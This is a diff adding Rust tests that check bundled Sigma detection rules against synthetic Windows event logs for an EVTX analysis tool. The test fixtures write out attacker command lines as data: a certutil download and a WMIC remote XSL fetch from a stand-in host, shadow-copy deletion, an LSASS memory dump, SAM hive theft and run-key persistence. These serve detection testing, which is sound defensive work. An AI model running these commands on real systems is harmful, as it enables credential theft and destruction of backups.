@@ -4,10 +4,11 @@ use evtx_core::analysis::{
 use evtx_core::discover_evtx_files;
 use evtx_core::model::{EventRecord, PresetFilter, Severity};
 use evtx_core::reader::normalize_event_json;
-use evtx_core::sigma::{parse_sigma_yaml, run_sigma_rules};
+use evtx_core::sigma::{load_sigma_rules_dir, parse_sigma_yaml, run_sigma_rules};
 use serde_json::json;
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, BTreeSet};
 use std::fs;
+use std::path::Path;
 use std::time::{SystemTime, UNIX_EPOCH};
 
 fn manual_event(
@@ -459,4 +460,261 @@ fn discover_evtx_files_finds_nested_logs_and_skips_build_dirs() {
     assert!(discover_evtx_files(&root.join("missing")).is_empty());
 
     let _ = fs::remove_dir_all(&root);
+}
+
+fn bundled_rules_dir() -> std::path::PathBuf {
+    Path::new(env!("CARGO_MANIFEST_DIR")).join("../../rules")
+}
+
+#[test]
+fn bundled_sigma_rules_all_parse_with_zero_skipped() {
+    let rules_dir = bundled_rules_dir();
+    let disk_rule_files = fs::read_dir(&rules_dir)
+        .unwrap()
+        .filter_map(|entry| entry.ok())
+        .filter(|entry| {
+            entry
+                .path()
+                .extension()
+                .and_then(|ext| ext.to_str())
+                .is_some_and(|ext| matches!(ext, "yml" | "yaml"))
+        })
+        .count();
+
+    let rules = load_sigma_rules_dir(&rules_dir).unwrap();
+    assert!(
+        disk_rule_files >= 13,
+        "expected at least 13 bundled Sigma rules, found {disk_rule_files}"
+    );
+    assert_eq!(
+        rules.len(),
+        disk_rule_files,
+        "every bundled YAML file must parse into a Sigma rule (zero skipped)"
+    );
+
+    let ids: BTreeSet<&str> = rules.iter().map(|rule| rule.id.as_str()).collect();
+    assert_eq!(
+        ids.len(),
+        rules.len(),
+        "bundled Sigma rule ids must be unique"
+    );
+
+    let expected_ids = [
+        "6d1a4f02-2c31-4a7b-9e10-100000000001", // audit_log_cleared
+        "6d1a4f02-2c31-4a7b-9e10-100000000002", // shadow_copy_deletion
+        "6d1a4f02-2c31-4a7b-9e10-100000000003", // lolbin_download
+        "6d1a4f02-2c31-4a7b-9e10-100000000004", // wmi_process_spawn
+        "6d1a4f02-2c31-4a7b-9e10-100000000005", // new_service_installed
+        "6d1a4f02-2c31-4a7b-9e10-100000000006", // scheduled_task_creation
+        "6d1a4f02-2c31-4a7b-9e10-100000000007", // local_user_created
+        "6d1a4f02-2c31-4a7b-9e10-100000000008", // run_key_modification
+        "6d1a4f02-2c31-4a7b-9e10-100000000009", // lsass_dump_cmdline
+        "6d1a4f02-2c31-4a7b-9e10-100000000010", // ntds_sam_dump
+        "6d1a4f02-2c31-4a7b-9e10-100000000011", // rdp_failed_logon
+        "6d1a4f02-2c31-4a7b-9e10-100000000012", // remote_service_exec
+        "7f5d7ea5-0f2f-4d38-8f1a-6b2f1a9c0001", // wmic_remote_xsl
+        "9b2f5a10-4c9d-4a8e-b3c1-77e810c21001", // suspicious_powershell
+    ];
+    for id in expected_ids {
+        assert!(ids.contains(id), "missing bundled Sigma rule id {id}");
+    }
+}
+
+#[test]
+fn bundled_sigma_rules_match_representative_events() {
+    let rules = load_sigma_rules_dir(&bundled_rules_dir()).unwrap();
+    let events = vec![
+        // 1: suspicious_powershell
+        manual_event(
+            1,
+            1,
+            Severity::Info,
+            &[
+                ("Image", "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"),
+                ("CommandLine", "powershell.exe -NoP -EncodedCommand SQBFAFgA"),
+            ],
+        ),
+        // 2: wmic_remote_xsl
+        manual_event(
+            2,
+            1,
+            Severity::Info,
+            &[
+                ("Image", "C:\\Windows\\System32\\wbem\\WMIC.exe"),
+                ("CommandLine", "wmic process list /format:\"https://example.invalid/a.xsl\""),
+            ],
+        ),
+        // 3 and 4: audit_log_cleared (Security 1102 and System 104)
+        manual_event(3, 1102, Severity::Critical, &[("SubjectUserName", "admin")]),
+        manual_event(4, 104, Severity::Critical, &[("Provider", "EventLog")]),
+        // 5: shadow_copy_deletion
+        manual_event(
+            5,
+            1,
+            Severity::Info,
+            &[("CommandLine", "vssadmin.exe delete shadows /all /quiet")],
+        ),
+        // 6: lolbin_download
+        manual_event(
+            6,
+            1,
+            Severity::Info,
+            &[
+                ("Image", "C:\\Windows\\System32\\certutil.exe"),
+                ("CommandLine", "certutil.exe -urlcache -split -f http://example.invalid/a.exe"),
+            ],
+        ),
+        // 7: wmi_process_spawn
+        manual_event(
+            7,
+            1,
+            Severity::Info,
+            &[
+                ("ParentImage", "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe"),
+                ("Image", "C:\\Windows\\System32\\cmd.exe"),
+                ("CommandLine", "cmd.exe /c whoami"),
+            ],
+        ),
+        // 8: new_service_installed
+        manual_event(
+            8,
+            7045,
+            Severity::Info,
+            &[
+                ("ServiceName", "UpdaterSvc"),
+                ("ImagePath", "C:\\Users\\Public\\UpdaterSvc.exe"),
+            ],
+        ),
+        // 9: scheduled_task_creation
+        manual_event(
+            9,
+            1,
+            Severity::Info,
+            &[
+                ("Image", "C:\\Windows\\System32\\schtasks.exe"),
+                (
+                    "CommandLine",
+                    "schtasks.exe /create /tn Updater /tr \"powershell.exe -enc AAA\" /sc onlogon",
+                ),
+            ],
+        ),
+        // 10: local_user_created
+        manual_event(10, 4720, Severity::Info, &[("TargetUserName", "backdoor")]),
+        // 11: run_key_modification
+        manual_event(
+            11,
+            13,
+            Severity::Info,
+            &[
+                (
+                    "TargetObject",
+                    "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater",
+                ),
+                ("Details", "powershell.exe -w hidden -enc AAA"),
+            ],
+        ),
+        // 12: lsass_dump_cmdline
+        manual_event(
+            12,
+            1,
+            Severity::Info,
+            &[
+                ("Image", "C:\\Windows\\System32\\rundll32.exe"),
+                (
+                    "CommandLine",
+                    "rundll32.exe C:\\Windows\\System32\\comsvcs.dll MiniDump 624 C:\\Temp\\lsass.dmp full",
+                ),
+            ],
+        ),
+        // 13: ntds_sam_dump
+        manual_event(
+            13,
+            1,
+            Severity::Info,
+            &[
+                ("Image", "C:\\Windows\\System32\\reg.exe"),
+                ("CommandLine", "reg.exe save hklm\\sam C:\\Temp\\sam.hiv /y"),
+            ],
+        ),
+        // 14: rdp_failed_logon (external address -> hit)
+        manual_event(
+            14,
+            4625,
+            Severity::Warning,
+            &[
+                ("LogonType", "10"),
+                ("IpAddress", "203.0.113.5"),
+                ("TargetUserName", "admin"),
+            ],
+        ),
+        // 15: rdp_failed_logon loopback -> filtered, must not hit
+        manual_event(
+            15,
+            4625,
+            Severity::Warning,
+            &[
+                ("LogonType", "10"),
+                ("IpAddress", "127.0.0.1"),
+                ("TargetUserName", "admin"),
+            ],
+        ),
+        // 16: remote_service_exec
+        manual_event(
+            16,
+            1,
+            Severity::Info,
+            &[
+                ("ParentImage", "C:\\Windows\\System32\\services.exe"),
+                ("Image", "C:\\Windows\\System32\\cmd.exe"),
+                ("CommandLine", "cmd.exe /c whoami"),
+            ],
+        ),
+        // 17: benign PowerShell -> must not hit
+        manual_event(
+            17,
+            1,
+            Severity::Info,
+            &[
+                ("Image", "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"),
+                ("CommandLine", "powershell.exe Get-Date"),
+            ],
+        ),
+    ];
+
+    let hits = run_sigma_rules(&events, &rules);
+    let got: BTreeSet<(u64, &str)> = hits
+        .iter()
+        .map(|hit| (hit.record_id, hit.rule_id.as_str()))
+        .collect();
+    let expected: BTreeSet<(u64, &str)> = BTreeSet::from([
+        (1, "9b2f5a10-4c9d-4a8e-b3c1-77e810c21001"),
+        (2, "7f5d7ea5-0f2f-4d38-8f1a-6b2f1a9c0001"),
+        (3, "6d1a4f02-2c31-4a7b-9e10-100000000001"),
+        (4, "6d1a4f02-2c31-4a7b-9e10-100000000001"),
+        (5, "6d1a4f02-2c31-4a7b-9e10-100000000002"),
+        (6, "6d1a4f02-2c31-4a7b-9e10-100000000003"),
+        (7, "6d1a4f02-2c31-4a7b-9e10-100000000004"),
+        (8, "6d1a4f02-2c31-4a7b-9e10-100000000005"),
+        (9, "6d1a4f02-2c31-4a7b-9e10-100000000006"),
+        (10, "6d1a4f02-2c31-4a7b-9e10-100000000007"),
+        (11, "6d1a4f02-2c31-4a7b-9e10-100000000008"),
+        (12, "6d1a4f02-2c31-4a7b-9e10-100000000009"),
+        (13, "6d1a4f02-2c31-4a7b-9e10-100000000010"),
+        (14, "6d1a4f02-2c31-4a7b-9e10-100000000011"),
+        (16, "6d1a4f02-2c31-4a7b-9e10-100000000012"),
+    ]);
+
+    assert_eq!(
+        got, expected,
+        "bundled rules must hit only the intended events"
+    );
+    assert_eq!(hits.len(), expected.len());
+    assert!(
+        !hits.iter().any(|hit| hit.record_id == 15),
+        "loopback filter failed"
+    );
+    assert!(
+        !hits.iter().any(|hit| hit.record_id == 17),
+        "benign PowerShell must not hit"
+    );
 }
